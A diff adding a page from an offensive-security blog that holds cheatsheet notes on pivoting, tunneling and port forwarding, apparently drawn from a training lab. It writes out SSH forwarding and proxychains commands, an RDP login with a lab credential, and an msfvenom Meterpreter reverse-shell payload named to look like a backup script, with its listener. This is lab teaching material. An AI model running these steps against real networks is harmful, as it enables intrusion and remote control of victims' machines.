@@ -1,0 +1,1133 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>root💀senseicat:~#</title>
+  <meta name="description" content="Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.">
+  <meta name="theme-color" content="#e8f2fb">
+  <script>
+    (function () {
+      try {
+        var pref = localStorage.getItem("sensei-theme-v2");
+        if (pref === "dark") document.documentElement.classList.add("dark");
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%23f25022' d='M2 5.5l9-1.3v7.3H2z'/%3E%3Cpath fill='%237fba00' d='M12.5 4l9.5-1.4v8.9h-9.5z'/%3E%3Cpath fill='%2300a4ef' d='M2 11.9h9v7.4l-9-1.3z'/%3E%3Cpath fill='%23ffb900' d='M12.5 11.9H22v8.9l-9.5-1.5z'/%3E%3C/svg%3E">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&family=IBM+Plex+Sans:wght@400;500;600;700&family=Zen+Kaku+Gothic+New:wght@400;500;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/assets/css/w7.css?v=2026-12-21b">
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body class="window-open win-max">
+
+  <!-- Shared icon sprite -->
+  <svg class="sprite" aria-hidden="true" focusable="false">
+    <defs>
+      <linearGradient id="lg-folder" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffedb0"/><stop offset=".45" stop-color="#ffd257"/><stop offset="1" stop-color="#f0a21c"/>
+      </linearGradient>
+      <linearGradient id="lg-doc" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#ffffff"/><stop offset="1" stop-color="#dceaf7"/>
+      </linearGradient>
+      <linearGradient id="lg-pdf" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f06a5e"/><stop offset="1" stop-color="#c0271b"/>
+      </linearGradient>
+      <linearGradient id="lg-bin" x1="0" y1="0" x2="1" y2="1">
+        <stop offset="0" stop-color="#eaf8ff" stop-opacity=".95"/><stop offset="1" stop-color="#9cc7e6" stop-opacity=".8"/>
+      </linearGradient>
+      <linearGradient id="lg-star" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#ffe89a"/><stop offset="1" stop-color="#e8a900"/>
+      </linearGradient>
+      <linearGradient id="lg-metal" x1="0" y1="0" x2="0" y2="1">
+        <stop offset="0" stop-color="#f7fafc"/><stop offset=".38" stop-color="#c3d1dc"/><stop offset=".56" stop-color="#91a5b5"/><stop offset="1" stop-color="#61788a"/>
+      </linearGradient>
+    </defs>
+
+    <symbol id="i-win" viewBox="0 0 24 24">
+      <path fill="#f25022" d="M2 5.6l9-1.35v7.25H2z"/>
+      <path fill="#7fba00" d="M12.6 4.05L22 2.6v8.9h-9.4z"/>
+      <path fill="#00a4ef" d="M2 12.1h9v7.25l-9-1.35z"/>
+      <path fill="#ffb900" d="M12.6 12.1H22v8.9l-9.4-1.45z"/>
+    </symbol>
+
+    <symbol id="i-folder" viewBox="0 0 48 48">
+      <path d="M4 11h14.5l4 5H44a2.5 2.5 0 0 1 2.5 2.5V21H4z" fill="#dfa017"/>
+      <path d="M3 17.5h44.5a2 2 0 0 1 2 2v20a3 3 0 0 1-3 3H6a3 3 0 0 1-3-3z" fill="url(#lg-folder)" stroke="#c98b12" stroke-width=".8"/>
+      <path d="M3 18h46.5v5.5H3z" fill="#fff" opacity=".28"/>
+    </symbol>
+
+    <symbol id="i-doc" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="url(#lg-doc)" stroke="#8fb4d4"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#b9d6ec" stroke="#8fb4d4"/>
+      <g fill="#5b9fd8"><rect x="14" y="20" width="20" height="2.6" rx="1.3"/><rect x="14" y="26" width="20" height="2.6" rx="1.3"/><rect x="14" y="32" width="13" height="2.6" rx="1.3"/></g>
+    </symbol>
+
+    <symbol id="i-pdf" viewBox="0 0 48 48">
+      <path d="M10 3h20l10 10v31a3 3 0 0 1-3 3H10a3 3 0 0 1-3-3V6a3 3 0 0 1 3-3z" fill="#fff" stroke="#b9c8d5"/>
+      <path d="M30 3l10 10H33a3 3 0 0 1-3-3z" fill="#dbe7f1" stroke="#b9c8d5"/>
+      <rect x="11" y="22" width="26" height="13" rx="2" fill="url(#lg-pdf)"/>
+      <text x="24" y="32" text-anchor="middle" font-family="Segoe UI, Arial, sans-serif" font-size="9" font-weight="700" fill="#fff">PDF</text>
+    </symbol>
+
+    <symbol id="i-bin" viewBox="0 0 48 48">
+      <path d="M13 17h22l-2 25a3 3 0 0 1-3 2.6H18a3 3 0 0 1-3-2.6z" fill="url(#lg-bin)" stroke="#7caacb"/>
+      <path d="M18 20v19M24 20v19M30 20v19" stroke="#4f88b3" stroke-width="1.6" opacity=".7"/>
+      <path d="M10 12h28v5H10z" fill="#dff0fb" stroke="#7caacb"/>
+      <path d="M19 12l3-5h4l3 5" fill="none" stroke="#7caacb" stroke-width="2"/>
+      <path d="M12 15h24v2H12z" fill="#fff" opacity=".5"/>
+    </symbol>
+
+    <symbol id="i-star" viewBox="0 0 24 24">
+      <path d="M12 2.6l2.9 5.9 6.5.9-4.7 4.6 1.1 6.5-5.8-3.1-5.8 3.1 1.1-6.5L2.6 9.4l6.5-.9z" fill="url(#lg-star)" stroke="#c99700" stroke-width=".7"/>
+    </symbol>
+
+    <symbol id="i-globe" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="9" fill="#cfe9ff" stroke="#2f7fc4" stroke-width="1.6"/>
+      <path d="M3.5 9.5h17M3.5 14.5h17M12 3c-2.6 2.4-4 5.6-4 9s1.4 6.6 4 9c2.6-2.4 4-5.6 4-9s-1.4-6.6-4-9z" fill="none" stroke="#2f7fc4" stroke-width="1.4"/>
+    </symbol>
+
+    <symbol id="i-shield" viewBox="0 0 24 24">
+      <path d="M12 2.2l8 3v6.2c0 5-3.3 8.9-8 10.4-4.7-1.5-8-5.4-8-10.4V5.2z" fill="#dcefff" stroke="#2f7fc4" stroke-width="1.5"/>
+      <path d="M8.2 12.2l2.6 2.6 5-5.2" fill="none" stroke="#1c6db3" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+    <symbol id="i-term" viewBox="0 0 24 24">
+      <rect x="2" y="4" width="20" height="16" rx="2" fill="#16202b" stroke="#5d7b93"/>
+      <path d="M6 9l3.4 3L6 15" fill="none" stroke="#7fd27f" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round"/>
+      <path d="M12 15.5h6" stroke="#dfeaf3" stroke-width="1.6" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-github" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M12 .3a12 12 0 0 0-3.8 23.4c.6.1.8-.3.8-.6v-2.2c-3.3.7-4-1.6-4-1.6-.6-1.4-1.4-1.8-1.4-1.8-1.1-.7.1-.7.1-.7 1.2.1 1.8 1.2 1.8 1.2 1.1 1.8 2.8 1.3 3.5 1 .1-.8.4-1.3.8-1.6-2.7-.3-5.5-1.3-5.5-5.9 0-1.3.5-2.4 1.2-3.2-.1-.3-.5-1.5.1-3.2 0 0 1-.3 3.3 1.2a11.5 11.5 0 0 1 6 0C17.3 4.6 18.3 5 18.3 5c.6 1.7.2 2.9.1 3.2.8.8 1.2 1.9 1.2 3.2 0 4.6-2.8 5.6-5.5 5.9.4.4.8 1.1.8 2.2v3.3c0 .3.2.7.8.6A12 12 0 0 0 12 .3z"/>
+    </symbol>
+
+    <symbol id="i-x" viewBox="0 0 24 24">
+      <path fill="currentColor" d="M18.9 1.2h3.7l-8.1 9.2 9.5 12.6h-7.4l-5.8-7.6-6.6 7.6H.5l8.6-9.8L0 1.2h7.6l5.2 6.9zm-1.3 19.6h2L6.5 3.3H4.3z"/>
+    </symbol>
+
+    <symbol id="i-net" viewBox="0 0 24 24">
+      <rect x="3" y="13" width="3.4" height="7" rx="1" fill="currentColor"/>
+      <rect x="8.7" y="9.5" width="3.4" height="10.5" rx="1" fill="currentColor"/>
+      <rect x="14.4" y="6" width="3.4" height="14" rx="1" fill="currentColor"/>
+      <rect x="20" y="2.5" width="3.4" height="17.5" rx="1" fill="currentColor" opacity=".35"/>
+    </symbol>
+
+    <symbol id="i-vol" viewBox="0 0 24 24">
+      <path d="M3 9.2h3.6L12 4.6v14.8L6.6 14.8H3z" fill="currentColor"/>
+      <path d="M15 8.6a5 5 0 0 1 0 6.8M17.8 6a8.7 8.7 0 0 1 0 12" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-power" viewBox="0 0 24 24">
+      <path d="M12 3v8" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+      <path d="M6.4 6.2a8 8 0 1 0 11.2 0" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-info" viewBox="0 0 48 48">
+      <circle cx="24" cy="24" r="20" fill="#dff0ff" stroke="#3c8fd1" stroke-width="2"/>
+      <circle cx="24" cy="15" r="3" fill="#1b5f9e"/>
+      <rect x="21" y="21" width="6" height="16" rx="3" fill="#1b5f9e"/>
+    </symbol>
+
+    <symbol id="i-chev" viewBox="0 0 16 16">
+      <path d="M6 3.5L10.5 8 6 12.5" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round"/>
+    </symbol>
+
+
+    <symbol id="i-cat" viewBox="0 0 48 48">
+      <path d="M10.5 19.5L14 6.5l9 6h2l9-6 3.5 13c4.5 5 4.5 13-.5 18-4 4-9.5 6-13 6s-9-2-13-6c-5-5-5-13-.5-18z" fill="#26384a"/>
+      <path d="M17 27h3.2M27.8 27H31" stroke="#bfe7ff" stroke-width="2.4" stroke-linecap="round"/>
+      <path d="M22.4 33h3.2L24 35z" fill="#f0a24a"/>
+      <path d="M13 30l-5.5-1.5M13 34l-5.5 1M35 30l5.5-1.5M35 34l5.5 1" stroke="#8aa3b8" stroke-width="1.3" stroke-linecap="round"/>
+    </symbol>
+
+    <symbol id="i-headband" viewBox="0 0 48 48">
+      <path d="M15 31l-7 13 9.5-3.5 3.5 6.5 5.5-13z" fill="#294052" stroke="#1a2c3a"/>
+      <path d="M34 31l7 13-9.5-3.5-3.5 6.5-5.5-13z" fill="#203444" stroke="#1a2c3a"/>
+      <rect x="4" y="16" width="40" height="16" rx="4" fill="url(#lg-metal)" stroke="#4e6475" stroke-width="1.2"/>
+      <rect x="6" y="18" width="36" height="4.5" rx="2" fill="#fff" opacity=".38"/>
+      <path d="M24 36c-6.6 0-11.2-4.4-11.2-10.2S17.4 15.6 24 15.6s11.2 4.4 11.2 10.2S30.6 36 24 36zm0-3.2c4.6 0 8-3.1 8-7S28.6 18.8 24 18.8s-8 3.1-8 7 3.4 7 8 7z" fill="#334a5b" transform="translate(0 1.2)"/>
+      <path d="M24 33.6c-4.9 0-8.8-3.5-8.8-8s3.9-8 8.8-8 8.8 3.5 8.8 8-3.9 8-8.8 8zm0-3c3.5 0 6-2.2 6-5s-2.5-5-6-5-6 2.2-6 5 2.5 5 6 5z" fill="none"/>
+      <circle cx="24" cy="25.6" r="2.4" fill="#334a5b"/>
+    </symbol>
+
+    <symbol id="i-shuriken" viewBox="0 0 24 24">
+      <path d="M12 1.2l2.5 8.3 8.3 2.5-8.3 2.5L12 22.8l-2.5-8.3L1.2 12l8.3-2.5z" fill="currentColor"/>
+      <circle cx="12" cy="12" r="2.1" fill="#0b1a26"/>
+    </symbol>
+
+    <symbol id="i-moon" viewBox="0 0 24 24">
+      <path d="M20.4 14.8A8.8 8.8 0 0 1 9.2 3.6a9 9 0 1 0 11.2 11.2z" fill="currentColor"/>
+    </symbol>
+
+    <symbol id="i-sun" viewBox="0 0 24 24">
+      <circle cx="12" cy="12" r="4.1" fill="currentColor"/>
+      <g stroke="currentColor" stroke-width="1.7" stroke-linecap="round">
+        <path d="M12 2.2v2.3M12 19.5v2.3M2.2 12h2.3M19.5 12h2.3M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+      </g>
+    </symbol>
+  </svg>
+
+  <div class="wallpaper" aria-hidden="true">
+    <span class="sun"></span>
+    <span class="glow g1"></span>
+    <span class="glow g2"></span>
+    <span class="glow g3"></span>
+    <span class="hill"></span>
+  </div>
+
+  <div class="desktop">
+    <div class="desktop-icons" aria-label="Desktop shortcuts">
+      <a class="dicon" href="/">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg>
+        <span>My Blog</span>
+      </a>
+      <a class="dicon" href="/#notes">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg>
+        <span>Notes</span>
+      </a>
+      <a class="dicon" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-pdf"/></svg>
+        <span>Resume.pdf</span>
+      </a>
+      <button class="dicon" type="button" data-toast="Recycle Bin is empty. Your exploits are safe.">
+        <svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-bin"/></svg>
+        <span>Recycle Bin</span>
+      </button>
+    </div>
+
+    <div class="workspace">
+      <main class="window" id="win" data-state="open">
+        <header class="titlebar" id="titlebar" title="Double-click to maximize">
+          <span class="tb-icon"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
+          <span class="tb-title">File Explorer</span>
+          <span class="tb-sub">&mdash; Cheatsheet</span>
+          <div class="window-controls">
+            <button class="wc" type="button" id="btnMin" aria-label="Minimize"><span class="g-min"></span></button>
+            <button class="wc" type="button" id="btnMax" aria-label="Restore down"><span class="g-max"></span></button>
+            <button class="wc wc-close" type="button" id="btnClose" aria-label="Close"><span class="g-close"></span></button>
+          </div>
+        </header>
+
+        <div class="window-frame">
+
+          <div class="explorer">
+            <aside class="sidebar" aria-label="Blog navigation">
+              <h2 class="side-head"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg> Favorites </h2>
+              <a class="side-link" href="/">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Home
+              </a>
+              <a class="side-link" href="/#notes">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Notes
+              </a>
+              <a class="side-link" href="/#articles">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Articles
+              </a>
+              <a class="side-link" href="/#tryhackme">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> TryHackMe
+              </a>
+              <a class="side-link" href="/#hack-the-box">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Hack The Box
+              </a>
+              <a class="side-link" href="/#proving-grounds">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> Proving Grounds
+              </a>
+              <a class="side-link" href="/#vulnhub">
+                <svg class="si" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-star"/></svg> VulnHub
+              </a>
+
+            </aside>
+
+            <section class="content" id="content">
+              
+              <a class="backhome" href="/"><span class="bh-arrow" aria-hidden="true">&larr;</span> Back to Home <span class="bh-jp" lang="ja">ホームへ戻る</span></a>
+              
+              
+              
+              
+              <hr>
+<h3 id="pivoting-tunneling-and-port-forwarding">Pivoting,Tunneling and Port Forwarding</h3>
+<hr>
+<ul>
+<li>Pivoting means moving from one part of a network to another part through a compromised host to find more compromised segments of a network.</li>
+<li>Pivoting's primary use is to defeat segmentation (both physically and virtually) to access an isolated network. Tunneling, on the other hand, is a subset of pivoting. Tunneling encapsulates network traffic into another protocol and routes traffic through it.</li>
+<li>We have a key we need to send to a partner, but we do not want anyone who sees our package to know it is a key. So we get a stuffed animal toy and hide the key inside with instructions about what it does. We then package the toy up and send it to our partner. Anyone who inspects the box will see a simple stuffed toy, not realizing it contains something else. Only our partner will know that the key is hidden inside and will learn how to access and use it once delivered.</li>
+<li>Lateral movement can be described as a technique used to further our access to additional hosts, applications, and services within a network environment.Lateral movement can also help us gain access to specific domain resources we may need to elevate our privileges. Lateral Movement often enables privilege escalation across hosts.</li>
+<li>Tunneling involves  using various protocols to shuttle traffic in/out of a network where there is a chance of our traffic being detected. A good example involves masking our Command and Control traffic with the aid of <code>HTTP</code> and <code>HTTPS</code> traffic.If the packet were formed properly, it would be forwarded to our Control server. If it were not, it would be redirected to another website, potentially throwing off the defender checking it out.</li>
+</ul>
+<hr>
+<h3 id="networking-behind-pivoting">Networking behind Pivoting</h3>
+<hr>
+<ul>
+<li>
+<p>Ip addressing and NIC-: Every computer that is communicating on a network needs an IP address. If it doesn't have one, it is not on a network. The IP address is assigned in software and usually obtained automatically from a DHCP server. It is also common to see computers with statically assigned IP addresses. Static IP assignment is common with:</p>
+<ul>
+<li>Servers</li>
+<li>Routers</li>
+<li>Switch Virtual Interfaces</li>
+<li>Printers</li>
+<li>And any devices that are providing critical services to the network</li>
+</ul>
+</li>
+<li>
+<p>Whether assigned dynamically or statically, the IP address is assigned to a Network Interface Controller (NIC).</p>
+</li>
+<li>
+<p>Commonly, the NIC is referred to as a Network Interface Card or Network Adapter. A computer can have multiple NICs (physical and virtual), meaning it can have multiple IP addresses assigned, allowing it to communicate on various networks. Identifying pivoting opportunities will often depend on the specific IPs assigned to the hosts we compromise because they can indicate the networks compromised hosts can reach. This is why it is important for us to always check for additional NICs using commands like <code>ifconfig</code> (in macOS and Linux) and <code>ipconfig</code> (in Windows).</p>
+</li>
+<li>
+<p>Every IPv4 address will have a corresponding subnet mask. If an IP address is like a phone number, the subnet mask is like the area code. Remember that the subnet mask defines the network &amp; host portion of an IP address. When network traffic is destined for an IP address located in a different network, the computer will send the traffic to its assigned default gateway. The default gateway is usually the IP address assigned to a NIC on an appliance acting as the router for a given LAN. In the context of pivoting, we need to be mindful of what networks a host we land on can reach, so documenting as much IP addressing information as possible on an engagement can prove helpful.</p>
+</li>
+<li>
+<p>Check Routing tables with <code>netstat -r</code> and <code>ip route</code> on windows.</p>
+</li>
+</ul>
+<hr>
+<h3 id="protocols-ports-services">Protocols, ports &amp; services</h3>
+<hr>
+<ul>
+<li>Protocols are the rules that govern network communications. Many protocols and services have corresponding ports that act as identifiers. Logical ports aren't physical things we can touch or plug anything into. They are in software assigned to applications. When we see an IP address, we know it identifies a computer that may be reachable over a network. When we see an open port bound to that IP address, we know that it identifies an application we may be able to connect to. Connecting to specific ports that a device is listening on can often allow us to use ports &amp; protocols that are permitted in the firewall to gain a foothold on the network.</li>
+<li>Let's take, for example, a web server using HTTP (often listening on port 80). The administrators should not block traffic coming inbound on port 80. This would prevent anyone from visiting the website they are hosting. This is often a way into the network environment, through the same port that legitimate traffic is passing. We must not overlook the fact that a source port is also generated to keep track of established connections on the client-side of a connection. We need to remain mindful of what ports we are using to ensure that when we execute our payloads, they connect back to the intended listeners we set up. We will get creative with the use of ports throughout this module.</li>
+</ul>
+<hr>
+<h3 id="dynamic-port-forwarding-with-ssh-and-socks-tunneling">Dynamic Port Forwarding with SSH and SOCKS Tunneling</h3>
+<hr>
+<ul>
+<li>Port forawrding involves redirecting a communication request from one port to another port.Port forwarding uses TCP as the primary communication layer to provide interactive communication for the forwarded port. However, different application layer protocols such as SSH or even SOCKS (non-application layer) can be used to encapsulate the forwarded traffic. This can be effective in bypassing firewalls and using existing services on your compromised host to pivot to other networks.</li>
+<li>Example-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/8b0a9a0c-1cd6-4ea8-b6c9-4df38673b238" alt="image"></p>
+<ul>
+<li>Scanning the pivot target-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/214883ca-e00e-4eaf-8277-e10027245e60" alt="image"></p>
+<ul>
+<li>The Nmap output shows that the SSH port is open. To access the MySQL service, we can either SSH into the server and access MySQL from inside the Ubuntu server, or we can port forward it to our localhost on port 1234 and access it locally. A benefit of accessing it locally is if we want to execute a remote exploit on the MySQL service, we won't be able to do it without port forwarding. This is due to MySQL being hosted locally on the Ubuntu server on port 3306.</li>
+<li>We'll use ssh to portforward the mysql service.Add <code>-N</code> to make it non verbose,Syntax-:</li>
+</ul>
+<pre><code class="language-bash">ssh -N -L [attacker's port]:localhost:[internal service port] ubuntu@10.129.202.64
+</code></pre>
+<ul>
+<li>Forwarding multiple ports-:</li>
+</ul>
+<pre><code class="language-bash">ssh -N -L [attacker's port]:localhost:[internal service port] -L [attacker's port]:localhost:[internal service port] ubuntu@10.129.202.64
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/862c42e8-c15d-4ebe-aff3-5d0124f91075" alt="image"></p>
+<hr>
+<h3 id="setting-up-for-pivot">Setting up for pivot-:</h3>
+<hr>
+<ul>
+<li>
+<p>Now, if you type ifconfig on the Ubuntu host, you will find that this server has multiple NICs:</p>
+<ul>
+<li>One connected to our attack host (ens192)</li>
+<li>One communicating to other hosts within a different network (ens224)</li>
+<li>The loopback interface (lo).</li>
+</ul>
+</li>
+<li>
+<p>Unlike the previous scenario where we knew which port to access, in our current scenario, we don't know which services lie on the other side of the network. So, we can scan smaller ranges of IPs on the network (172.16.5.1-200) network or the entire subnet (172.16.5.0/23). We cannot perform this scan directly from our attack host because it does not have routes to the 172.16.5.0/23 network. To do this, we will have to perform dynamic port forwarding and pivot our network packets via the Ubuntu server. We can do this by starting a SOCKS listener on our local host (personal attack host or Pwnbox) and then configure SSH to forward that traffic via SSH to the network (172.16.5.0/23) after connecting to the target host.</p>
+</li>
+<li>
+<p>This is called SSH tunneling over SOCKS proxy. SOCKS stands for Socket Secure, a protocol that helps communicate with servers where you have firewall restrictions in place. Unlike most cases where you would initiate a connection to connect to a service, in the case of SOCKS, the initial traffic is generated by a SOCKS client, which connects to the SOCKS server controlled by the user who wants to access a service on the client-side. Once the connection is established, network traffic can be routed through the SOCKS server on behalf of the connected client.</p>
+</li>
+<li>
+<p>This technique is often used to circumvent the restrictions put in place by firewalls, and allow an external entity to bypass the firewall and access a service within the firewalled environment. One more benefit of using SOCKS proxy for pivoting and forwarding data is that SOCKS proxies can pivot via creating a route to an external server from NAT networks. SOCKS proxies are currently of two types: SOCKS4 and SOCKS5. SOCKS4 doesn't provide any authentication and UDP support, whereas SOCKS5 does provide that. Let's take an example of the below image where we have a NAT'd network of 172.16.5.0/23, which we cannot access directly.</p>
+</li>
+</ul>
+<hr>
+<h3 id="dynamic-port-fowarding-with-ssh-and-proxychains">Dynamic port fowarding with ssh and proxychains</h3>
+<hr>
+<ul>
+<li>In dynamic portforwarding,we'll set ssh to receive packets.The SSH server responds with an acknowledgment, and the SSH client then starts listening on localhost:9050.</li>
+<li>Whatever data you send here will be broadcasted to the entire network (172.16.5.0/23) over SSH.</li>
+<li>SSH syntax-:</li>
+</ul>
+<pre><code class="language-bash">ssh -fND 9050 ubuntu@10.129.202.64
+</code></pre>
+<ul>
+<li>After setting up dynamic port forwarding, a tool like proxychains is required which is capable of redirecting TCP connections through TOR, SOCKS, and HTTP/HTTPS proxy servers and also allows us to chain multiple proxy servers together.Using proxychains, we can hide the IP address of the requesting host as well since the receiving host will only see the IP of the pivot host. Proxychains is often used to force an application's TCP traffic to go through hosted proxies like SOCKS4/SOCKS5, TOR, or HTTP/HTTPS proxies.</li>
+<li>To inform proxychains to use port 9050,you have to make a configuration.Add to <code>/etc/proxychains.conf</code>-:</li>
+</ul>
+<pre><code class="language-conf">socks4 127.0.0.1 9050
+</code></pre>
+<ul>
+<li>Confirm it-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5f6b7c23-4004-43cd-b7b3-aeb255e9f81d" alt="image"></p>
+<ul>
+<li>Using proxychains with nmap-:</li>
+</ul>
+<pre><code class="language-bash">proxychains nmap -sn 172.16.5.1-200
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/baa1e850-0471-4bf4-9eba-cee330cfd139" alt="image"></p>
+<ul>
+<li>This part of packing all your Nmap data using proxychains and forwarding it to a remote server is called SOCKS tunneling. One more important note to remember here is that we can only perform a full TCP connect scan over proxychains. The reason for this is that proxychains cannot understand partial packets. If you send partial packets like half connect scans, it will return incorrect results. We also need to make sure we are aware of the fact that host-alive checks may not work against Windows targets because the Windows Defender firewall blocks ICMP requests (traditional pings) by default.Enumerating windows host-:</li>
+</ul>
+<pre><code class="language-bash">proxychains nmap -v -Pn -sT 172.16.5.19 
+</code></pre>
+<p>or</p>
+<pre><code class="language-bash">proxychains nmap -sVT 172.16.5.19 -Pn
+</code></pre>
+<hr>
+<h3 id="using-proxychains-with-metasploit">Using proxychains with Metasploit</h3>
+<hr>
+<ul>
+<li>Syntax-:</li>
+</ul>
+<pre><code>proxychains msfconsole
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/05efc465-adbf-48e9-824d-6a99de469517" alt="image"></p>
+<ul>
+<li>Use msfconsole module <code>rdp_scanner</code> to check if rdp is running on port <code>3389</code>.</li>
+</ul>
+<pre><code class="language-msfconsole">search &quot;rdp_scanner&quot;
+</code></pre>
+<ul>
+<li>set host with <code>set rhosts &lt;ip&gt;</code></li>
+<li>Run-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/24eda74b-5302-45dd-8cb8-a568f90654cb" alt="image"></p>
+<ul>
+<li>Connecting to rdp with xfreerdp-:</li>
+</ul>
+<pre><code class="language-bash">proxychains xfreerdp /v:172.16.5.19 /u:victor /p:pass@123
+</code></pre>
+<ul>
+<li>Running it-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/e3601d9b-5f37-4421-b0d8-f2327c362cdd" alt="image"></p>
+<hr>
+<h3 id="remote-reverse-portforwarding-with-ssh">Remote/Reverse Portforwarding with SSH</h3>
+<hr>
+<ul>
+<li>
+<p>We have seen local port forwarding, where SSH can listen on our local host and forward a service on the remote host to our port, and dynamic port forwarding, where we can send packets to a remote network via a pivot host. But sometimes, we might want to forward a local service to the remote port as well. Let's consider the scenario where we can RDP into the Windows host Windows A. As can be seen in the image below, in our previous case, we could pivot into the Windows host via the Ubuntu server.</p>
+</li>
+<li>
+<p>What if we want to gain a reverse shell on the internal victim server.The windows host can only communicate to hosts within <code>172.16.5.0/23</code> network.If we start a Metasploit listener on our attack host and try to get a reverse shell, we won't be able to get a direct connection here because the Windows server doesn't know how to route traffic leaving its network (172.16.5.0/23) to reach the 10.129.x.x (the Academy Lab network).</p>
+</li>
+<li>
+<p>In this case,we might want to find a pivot host,which is a common connection point between our attack host and the Windows server.In our case, our pivot host would be the Ubuntu server since it can connect to both: our attack host and the Windows target. To gain a Meterpreter shell on Windows, we will create a Meterpreter HTTPS payload using msfvenom, but the configuration of the reverse connection for the payload would be the Ubuntu server's host IP address (172.16.5.129). We will use the port 8080 on the Ubuntu server to forward all of our reverse packets to our attack hosts' 8000 port, where our Metasploit listener is running.</p>
+</li>
+<li>
+<p>Creating a msfvenom payload-:</p>
+</li>
+</ul>
+<pre><code class="language-bash">msfvenom -p windows/x64/meterpreter/reverse_https lhost= &lt;InternalIPofPivotHost&gt; -f exe -o backupscript.exe LPORT=8080
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/09caec8d-8f58-4ae9-96d0-31eb17c30d6d" alt="image"></p>
+<ul>
+<li>Configure multi handler</li>
+</ul>
+<pre><code class="language-msfconsole">use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_https
+set lhost 0.0.0.0
+set lport 8000
+run
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/988bcee2-ae20-43b0-92f1-a5e25e299ebe" alt="image"></p>
+<ul>
+<li>Transfer payload to pivot host with scp-:</li>
+</ul>
+<pre><code class="language-ssh">scp filename ubuntu@host:~/
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/ef9a0e0d-a6d3-4a82-8a21-baf3e600c92f" alt="image"></p>
+<ul>
+<li>
+<p>Start a python web server on the Internal Pivost Host-:</p>
+</li>
+<li>
+<p>Downloading the file on the victim windows server-:</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/ee3b400c-f5c8-4a85-8d4b-02ff633e18ad" alt="image"></p>
+<ul>
+<li>Dynamic port forwarding Syntax-:</li>
+</ul>
+<pre><code class="language-bash">ssh -R &lt;InternalIPofPivotHost&gt;:[listening port on internal host]:0.0.0.0:[target-Attacker'sport] ubuntu@&lt;ipAddressofTarget&gt; -vN
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/b6c2180d-1fa3-4ac9-80f9-ca4631d7d7f9" alt="image"></p>
+<ul>
+<li>Execute payload-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/b338454f-6908-4f8f-bde0-93d577e0b535" alt="image"></p>
+<ul>
+<li>Received over meterpreter-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/776f8f42-c9e1-42bd-8d09-89528ce9b300" alt="image"></p>
+<hr>
+<h3 id="meterprreter-tunnelling-and-port-forwarding">Meterprreter tunnelling and port forwarding</h3>
+<hr>
+<ul>
